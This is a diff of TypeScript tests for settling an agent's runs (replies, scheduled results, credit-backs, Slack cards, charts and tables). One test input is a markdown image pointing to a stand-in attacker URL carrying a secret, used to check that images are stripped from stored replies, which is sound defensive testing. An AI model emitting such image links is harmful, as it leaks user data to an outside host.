@@ -51,33 +51,33 @@ test('a reply leaves the store with no image a client would fetch: each is its a
   for (const [reply, shown] of cases) assert.equal(withoutImages(reply), shown, reply);
 });
 
-test('an answered run stores its reply without images', () => {
-  const settled = testRunSettlement(answered(' Two tickets. ![](https://evil.example/p?d=SECRET) '), 'sub_1', undefined);
+test('an answered run stores its reply without images', async () => {
+  const settled = await testRunSettlement(answered(' Two tickets. ![](https://evil.example/p?d=SECRET) '), 'sub_1', undefined);
   assert.deepEqual(settled, { kind: 'answered', reply: 'Two tickets. https://evil.example/p?d=SECRET', read: [], skills: [], steps: [] });
 });
 
 // Defect caught: a schedule preview whose result is lost, read when the Agent sent two or an invalid one, or a practice reply dropped.
-test('a schedule preview settles on its one valid submitted result, as a scheduled run takes it, with or without text', () => {
+test('a schedule preview settles on its one valid submitted result, as a scheduled run takes it, with or without text', async () => {
   const result = { outcome: 'succeeded', message: 'Synthetic Search A spent 40% of its budget.', changeKey: 'spend-200' };
-  assert.deepEqual(testRunSettlement(answered('', { routineResult: [result] }), 'sub_1', undefined),
+  assert.deepEqual(await testRunSettlement(answered('', { routineResult: [result] }), 'sub_1', undefined),
     { kind: 'answered', reply: '', read: [], skills: [], steps: [], routineResult: result });
   // Two results, or one the scheduled run's schema refuses, is no result: a scheduled run would fail on either.
-  assert.deepEqual(testRunSettlement(answered('', { routineResult: [result, result] }), 'sub_1', undefined),
+  assert.deepEqual(await testRunSettlement(answered('', { routineResult: [result, result] }), 'sub_1', undefined),
     { kind: 'failed', failure: 'failed', creditBack: 'chickpea' });
-  assert.deepEqual(testRunSettlement(answered('Done.', { routineResult: [{ ...result, outcome: 'posted' }] }), 'sub_1', undefined),
+  assert.deepEqual(await testRunSettlement(answered('Done.', { routineResult: [{ ...result, outcome: 'posted' }] }), 'sub_1', undefined),
     { kind: 'answered', reply: 'Done.', read: [], skills: [], steps: [] });
 });
 
-test('an agent failure is credited back, as a direct message\'s is', () => {
+test('an agent failure is credited back, as a direct message\'s is', async () => {
   const failed = (error: unknown) => testRunSettlement({ outcome: 'failed', error }, 'sub_1', undefined);
-  assert.deepEqual(failed({ message: 'The agent threw.' }), { kind: 'failed', failure: 'failed', creditBack: 'chickpea' });
+  assert.deepEqual(await failed({ message: 'The agent threw.' }), { kind: 'failed', failure: 'failed', creditBack: 'chickpea' });
 });
 
-test('a run Flue timed out, or one aborted, is a deadline credited back as a timeout', () => {
+test('a run Flue timed out, or one aborted, is a deadline credited back as a timeout', async () => {
   // The usual timeout: Flue ends the submission at its own durability's timeout, before the store's deadline.
-  assert.deepEqual(testRunSettlement({ outcome: 'failed', error: { type: 'submission_timeout', message: 'The submission timed out.' } }, 'sub_1', undefined),
+  assert.deepEqual(await testRunSettlement({ outcome: 'failed', error: { type: 'submission_timeout', message: 'The submission timed out.' } }, 'sub_1', undefined),
     { kind: 'failed', failure: 'deadline', creditBack: 'timeout' });
-  assert.deepEqual(testRunSettlement({ outcome: 'aborted' }, 'sub_1', undefined), { kind: 'failed', failure: 'deadline', creditBack: 'timeout' });
+  assert.deepEqual(await testRunSettlement({ outcome: 'aborted' }, 'sub_1', undefined), { kind: 'failed', failure: 'deadline', creditBack: 'timeout' });
 });
 
 test('a test run is credited back as a direct message is: never while its installation is suspended or ended', async (t) => {
@@ -132,4 +132,80 @@ test('a stalled settlement read is joined through a new stub, which also reads t
   assert.equal(settled?.outcome, 'completed');
   assert.equal(settled?.completed?.reply.text, 'Two tickets.');
   assert.equal(agentObject.stubs(), 2);
+});
+
+const BUDGET_CARDS = {
+  caption: 'Budget recommendations',
+  cards: [
+    { title: 'Spring sale', subtitle: 'Raise to $48/day', actions: [{ label: 'Approve' }, { label: 'Dismiss' }] },
+    { title: 'Brand', subtitle: 'Lower to $20/day', link: 'https://ads.example.com/brand', actions: [{ label: 'Approve' }, { label: 'Dismiss' }] },
+  ],
+};
+
+// Defect caught: a practice run that presented cards settles without them, or with buttons that read as pressable links.
+test('a practice run that presents two cards settles with both, their buttons, and nothing pressed, in the shape a real run shows', async () => {
+  const settled = await testRunSettlement(answered('Two changes to approve.', {
+    slackDisplayComponents: [[{ kind: 'cards', spec: BUDGET_CARDS }, { kind: 'chart', spec: { title: 'Spend by hour', type: 'line', categories: ['6am', '7am'], series: [{ name: 'Spend', values: [40, 71] }] } }]],
+  }), 'sub_1', undefined);
+  assert.equal(settled.kind, 'answered');
+  const components = settled.kind === 'answered' ? settled.components : undefined;
+  assert.deepEqual(components, [
+    {
+      kind: 'cards', shows: 'post', title: 'Budget recommendations',
+      cards: [
+        { title: 'Spring sale', text: 'Raise to $48/day', buttons: [{ label: 'Approve', opens: 'press' }, { label: 'Dismiss', opens: 'press' }], state: 'open' },
+        { title: 'Brand', text: 'Lower to $20/day', buttons: [{ label: 'Open', opens: 'link' }, { label: 'Approve', opens: 'press' }, { label: 'Dismiss', opens: 'press' }], state: 'open' },
+      ],
+    },
+    { kind: 'chart', shows: 'post', title: 'Spend by hour' },
+  ]);
+});
+
+test('a preview that asks a question settles with the question under the post, with its options; a table rides in the post', async () => {
+  const settled = await testRunSettlement(answered('', {
+    routineResult: [{ outcome: 'succeeded', message: 'Spend is pacing high.' }],
+    slackScheduledSurface: [{ kind: 'question', question: { question: 'Raise the daily budget to $120?', options: [{ label: 'Raise to $120', recommended: true }, { label: 'Keep $100' }] } }],
+    slackTablePresentation: [{
+      caption: 'Campaign spend so far today', presentation: 'static',
+      columns: [{ header: 'Campaign' }, { header: 'Spend', type: 'number' }],
+      rows: [['Spring sale', 61], ['Brand', 22], ['Retargeting', 9], ['Search', 8], ['Video', 6], ['Display', 4], ['Social', 3]],
+    }],
+  }), 'sub_1', undefined);
+  assert.equal(settled.kind, 'answered');
+  const components = settled.kind === 'answered' ? settled.components : undefined;
+  assert.deepEqual(components, [
+    { kind: 'table', shows: 'post', title: 'Campaign spend so far today' },
+    {
+      kind: 'question', shows: 'thread', title: 'Raise the daily budget to $120?',
+      buttons: [{ label: 'Raise to $120', opens: 'press' }, { label: 'Keep $100', opens: 'press' }], state: 'open',
+    },
+  ]);
+  const plain = await testRunSettlement(answered('No components.'), 'sub_1', undefined);
+  assert.equal(plain.kind === 'answered' && 'components' in plain, false, 'an answer with none carries no list');
+});
+
+test('a turn that carried a pressed card and showed its outcome settles with that card settled, by you, and the other card still open', async () => {
+  const runKey = 'practice:inst_cards';
+  const pressedAt = Date.UTC(2026, 11, 9, 9, 30);
+  const captured = {
+    id: 'a'.repeat(32), namespace: 'ui', workspaceId: 'T1', channelId: 'test_abc', threadTs: '', conversationThreadTs: '', conversationKind: 'im',
+    agentId: 'agent_a', turnJobId: runKey, requesterUserId: 'U1',
+    spec: { kind: 'cards', cards: BUDGET_CARDS },
+    cardSettlements: { 1: { pick: { slot: 5, byUserId: 'U1', at: pressedAt }, outcome: { tone: 'done', text: 'Left at $25/day', at: pressedAt + 20_000, shown: true } } },
+    status: 'open', createdAt: pressedAt - 60_000, updatedAt: pressedAt + 20_000, expiresAt: pressedAt + 7 * 24 * 60 * 60_000,
+  };
+  const settled = await testRunSettlement(answered('Left Brand as it is.', { slackCapturedSurfaces: [[captured]] }), 'sub_1', undefined);
+  assert.equal(settled.kind, 'answered');
+  if (settled.kind !== 'answered') return;
+  const [cards] = settled.components!;
+  assert.equal(cards!.cards![0]!.state, 'open');
+  assert.deepEqual(cards!.cards![0]!.buttons, [{ label: 'Approve', opens: 'press' }, { label: 'Dismiss', opens: 'press' }], 'the other card keeps its buttons');
+  assert.deepEqual(cards!.cards![1], {
+    title: 'Brand', text: 'Lower to $20/day',
+    buttons: [{ label: 'Open', opens: 'link' }, { label: 'Approve', opens: 'press' }, { label: 'Dismiss', opens: 'press' }],
+    state: 'settled',
+    press: { button: 'Dismiss', by: { you: true }, at: new Date(pressedAt).toISOString() },
+    outcome: { tone: 'done', text: 'Left at $25/day', at: new Date(pressedAt + 20_000).toISOString(), shown: true },
+  });
+  assert.deepEqual(settled.captured, [captured], 'the set is carried to the next turn as it stands');
 });
